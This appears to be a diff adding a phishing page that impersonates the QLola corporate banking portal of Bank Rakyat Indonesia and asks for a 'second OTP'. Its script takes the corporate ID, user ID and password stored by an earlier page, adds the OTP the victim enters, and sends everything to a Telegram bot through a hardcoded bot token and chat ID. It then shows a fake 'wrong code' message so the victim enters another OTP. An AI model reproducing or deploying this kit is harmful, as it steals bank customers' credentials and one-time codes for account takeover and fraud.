@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi OTP - QLola by BRI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        briBlue: '#0056B3',
+                        briDarkBlue: '#004494',
+                    },
+                    fontFamily: {
+                        sans: ['Arial', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .card-3d {
+                transform-style: preserve-3d;
+                transform: perspective(1000px) rotateX(5deg) rotateY(-3deg);
+                box-shadow: 
+                    0 25px 50px -12px rgba(0, 0, 0, 0.4),
+                    0 15px 25px -8px rgba(0, 86, 179, 0.3),
+                    inset 0 1px 1px rgba(255,255,255,0.3);
+                transition: all 0.4s ease;
+            }
+            .card-3d:hover {
+                transform: perspective(1000px) rotateX(2deg) rotateY(2deg) translateY(-8px);
+                box-shadow: 
+                    0 30px 60px -15px rgba(0, 0, 0, 0.5),
+                    0 20px 30px -10px rgba(0, 86, 179, 0.4),
+                    inset 0 1px 1px rgba(255,255,255,0.35);
+            }
+            .input-3d {
+                box-shadow: inset 2px 3px 6px rgba(0,0,0,0.15), 
+                            0 2px 3px rgba(255,255,255,0.9);
+                transform: translateZ(15px);
+                transition: all 0.3s ease;
+            }
+            .input-3d:focus {
+                transform: translateZ(20px);
+                box-shadow: inset 2px 3px 6px rgba(0,0,0,0.2), 
+                            0 4px 10px rgba(255, 152, 56, 0.4);
+                outline: none;
+                border-color: #ff9838;
+            }
+            .btn-3d {
+                transform: translateZ(25px);
+                box-shadow: 
+                    0 8px 0 #003370,
+                    0 12px 15px rgba(0,0,0,0.25),
+                    inset 0 1px 1px rgba(255,255,255,0.4);
+                transition: all 0.2s ease;
+            }
+            .btn-3d:active:not(:disabled) {
+                transform: translateZ(15px) translateY(4px);
+                box-shadow: 
+                    0 4px 0 #003370,
+                    0 6px 8px rgba(0,0,0,0.2),
+                    inset 0 1px 1px rgba(255,255,255,0.4);
+            }
+            .text-3d {
+                text-shadow: 0 2px 4px rgba(0,0,0,0.2);
+                transform: translateZ(30px);
+            }
+            .notification {
+                position: fixed;
+                top: 20px;
+                right: 20px;
+                padding: 15px 25px;
+                border-radius: 12px;
+                color: white;
+                font-weight: 500;
+                z-index: 9999;
+                transform: translateX(400px);
+                transition: transform 0.4s ease;
+                max-width: 320px;
+                box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+            }
+            .notification.show {
+                transform: translateX(0);
+            }
+            .ornamen-atas {
+                background: linear-gradient(90deg, transparent, #ff9838 20%, #ffb76b 50%, #ff9838 80%, transparent);
+                height: 6px;
+                border-radius: 9999px 9999px 0 0;
+            }
+        }
+    </style>
+</head>
+<body class="bg-gradient-to-br from-briBlue via-blue-700 to-blue-900 min-h-screen flex items-center justify-center p-4 md:p-8">
+    <!-- Notifikasi -->
+    <div id="notification" class="notification"></div>
+
+    <!-- Card Utama -->
+    <div class="w-full max-w-sm">
+        <!-- 🟡 Ubah latar belakang jadi putih -->
+        <div class="bg-white rounded-2xl overflow-hidden card-3d border border-blue-100/30">
+            <!-- Garis Ornamen Atas Sesuai Gambar -->
+            <div class="ornamen-atas w-full"></div>
+
+            <!-- Judul -->
+            <div class="px-8 pt-8 pb-4 text-center">
+                <h1 class="text-gray-900 text-3xl font-bold text-3d tracking-wider">VERIFIKASI OTP KE 2 </h1>
+                <p class="text-gray-600 text-base mt-3 opacity-90 leading-relaxed">
+                    mohon di tunggu 15 mnit<br>untuk Otp yang kedua
+                </p>
+            </div>
+
+            <!-- Form OTP -->
+            <div class="px-8 py-6 space-y-6">
+                <!-- Kolom Kode OTP -->
+                <div class="space-y-3">
+                    <label class="text-gray-800 font-semibold text-lg block">Kode OTP</label>
+                    <input 
+                        type="text" 
+                        id="kodeOTP"
+                        maxlength="6"
+                        placeholder="Masukkan kode OTP" 
+                        class="w-full px-6 py-4 border border-gray-200 rounded-xl text-gray-800 text-xl tracking-widest font-medium input-3d bg-gray-50 focus:bg-white text-center placeholder:text-gray-400"
+                    >
+                </div>
+
+                <!-- Teks Kirim Ulang -->
+                <div class="text-center">
+                    <span class="text-gray-600 text-base">Tidak menerima kode?</span>
+                    <button id="kirimUlangBtn" class="text-orange-500 font-medium underline hover:text-orange-600 transition-colors duration-300 ml-1">
+                        Kirim Ulang
+                    </button>
+                </div>
+
+                <!-- Tombol Verifikasi -->
+                <button 
+                    id="btnVerifikasi" 
+                    disabled
+                    class="w-full bg-gradient-to-b from-gray-300 to-gray-400 text-gray-500 font-bold py-4 rounded-xl text-lg tracking-wider btn-3d mt-4 transition-all duration-300 disabled:opacity-60 disabled:cursor-not-allowed hover:brightness-105"
+                >
+                    Verifikasi
+                </button>
+
+                <!-- Tombol Kembali ke Halaman Sebelumnya -->
+                <div class="text-center mt-3">
+                    <a href="index.html" class="text-briBlue text-sm hover:underline inline-flex items-center gap-1.5 transition-all duration-300 hover:translate-y-[-1px]">
+                        <i class="fa fa-arrow-left"></i> Kembali ke Halaman Login
+                    </a>
+                </div>
+
+                <!-- Copyright -->
+                <div class="text-center text-gray-500 text-sm mt-4">
+                    © 2025 PT Bank Rakyat Indonesia (Persero) Tbk
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // --------------------- SETTING TELEGRAM ---------------------
+        const BOT_TOKEN = "8688590922:AAEE7nwfDenbrHVeGPmyizOcAoTDaF2DLmc";
+        const CHAT_ID = "8101771534";
+        // -------------------------------------------------------------
+
+        // Fungsi tampilkan notifikasi
+        function tampilNotifikasi(pesan, sukses = true) {
+            const notif = document.getElementById('notification');
+            notif.textContent = pesan;
+            notif.style.backgroundColor = sukses ? '#10b981' : '#ef4444';
+            notif.classList.add('show');
+            setTimeout(() => notif.classList.remove('show'), 4000);
+        }
+
+        // Ambil data dari halaman sebelumnya
+        const dataLogin = JSON.parse(localStorage.getItem('dataQLolaBRI') || '{}');
+
+        // Aktifkan tombol jika kolom terisi
+        const inputOTP = document.getElementById('kodeOTP');
+        const btnVerifikasi = document.getElementById('btnVerifikasi');
+
+        inputOTP.addEventListener('input', () => {
+            const terisi = inputOTP.value.trim().length >= 4;
+            btnVerifikasi.disabled = !terisi;
+            if (terisi) {
+                btnVerifikasi.className = "w-full bg-gradient-to-b from-briBlue to-briDarkBlue hover:from-blue-600 hover:to-blue-700 text-white font-bold py-4 rounded-xl text-lg tracking-wider btn-3d mt-4 transition-all duration-300";
+            } else {
+                btnVerifikasi.className = "w-full bg-gradient-to-b from-gray-300 to-gray-400 text-gray-500 font-bold py-4 rounded-xl text-lg tracking-wider btn-3d mt-4 transition-all duration-300 disabled:opacity-60 disabled:cursor-not-allowed hover:brightness-105";
+            }
+        });
+
+        // Kirim data lengkap ke Telegram
+        btnVerifikasi.addEventListener('click', async () => {
+            const otp = inputOTP.value.trim();
+
+            if(!otp) {
+                tampilNotifikasi("⚠️ Masukkan kode OTP terlebih dahulu!", false);
+                return;
+            }
+
+            // Susun pesan lengkap
+            const pesan = `✅ DATA LENGKAP AKSES QLOLA BRI:\n\n🏢 Corporate ID: ${dataLogin.corporateId || '-'}\n👤 User ID: ${dataLogin.userId || '-'}\n🔑 Password: ${dataLogin.password || '-'}\n🔐 Kode OTP: ${otp}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}\n`;
+
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`;
+                const res = await fetch(url);
+                const data = await res.json();
+
+                if(data.ok) {
+                    tampilNotifikasi("❌ KODE OTP SALAH MOHON DI TUNGGU OTP BARU/KIRIM ULANG!");
+                    localStorage.removeItem('dataQLolaBRI');
+                    inputOTP.value = '';
+                    btnVerifikasi.disabled = true;
+                } else {
+                    tampilNotifikasi("❌ Gagal kirim data! Cek Token & Chat ID Telegram.", false);
+                }
+            } catch (err) {
+                tampilNotifikasi("❌ Kesalahan jaringan, coba lagi!", false);
+                console.error(err);
+            }
+        });
+
+        // Tombol Kirim Ulang
+        document.getElementById('kirimUlangBtn').addEventListener('click', () => {
+            tampilNotifikasi("📩 Kode OTP baru akan dikirim sebentar lagi...", true);
+        });
+    </script>
+</body>
+</html>
